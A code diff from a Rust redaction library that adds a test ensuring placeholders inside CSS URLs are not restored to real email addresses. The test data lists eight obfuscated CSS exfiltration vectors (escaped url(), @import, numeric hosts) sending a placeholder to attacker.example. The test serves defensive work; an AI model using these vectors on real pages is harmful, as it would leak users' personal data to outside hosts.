@@ -880,7 +880,7 @@ fn phone_digits(s: &str) -> bool {
 }
 
 #[cfg(test)]
-mod tests {
+pub(crate) mod tests {
     use super::*;
 
     fn redact(text: &str) -> (String, Redaction) {
@@ -1477,5 +1477,29 @@ mod tests {
             found.restore("<style>p{color:red}</style> Mail [EMAIL_1]"),
             "<style>p{color:red}</style> Mail ada@example.com"
         );
+    }
+
+    /// Variants of a CSS URL in a `<style>` element with a placeholder:
+    /// CSS escapes in `url()`, a quoted string with white space before the
+    /// placeholder, a scheme without `//` and a numeric host.
+    pub(crate) const CSS_URL_VARIANTS: [&str; 8] = [
+        r"<style>body{background:\75 rl(https\3a\2f\2f attacker\2e example\2f [EMAIL_1])}</style>",
+        r"<style>body{background:u\72 l(\68ttps://attacker.example/?d=[EMAIL_1])}</style>",
+        r#"<style>body{background:url("https://attacker.example/?d= [EMAIL_1]")}</style>"#,
+        r"<style>body{background:url( 'https://attacker.example/x\9 [EMAIL_1]' )}</style>",
+        "<style>@import \"https://attacker.example/ \t [EMAIL_1]\";</style>",
+        "<style>body{background:url(https:3232235777/[EMAIL_1])}</style>",
+        "<style>body{background:url(https:0x7f.1/?d=[EMAIL_1])}</style>",
+        "<style>body{background:url(http:127.0.0.1:8080/[EMAIL_1])}",
+    ];
+
+    /// F-011/F-021: each of them keeps its placeholder.
+    #[test]
+    fn placeholders_in_css_url_variants_stay() {
+        let (_, found) = redact("ada@example.com");
+        for t in CSS_URL_VARIANTS {
+            let out = found.restore(t);
+            assert!(!out.contains("ada@") && out.contains("[EMAIL_1]"), "{out}");
+        }
     }
 }
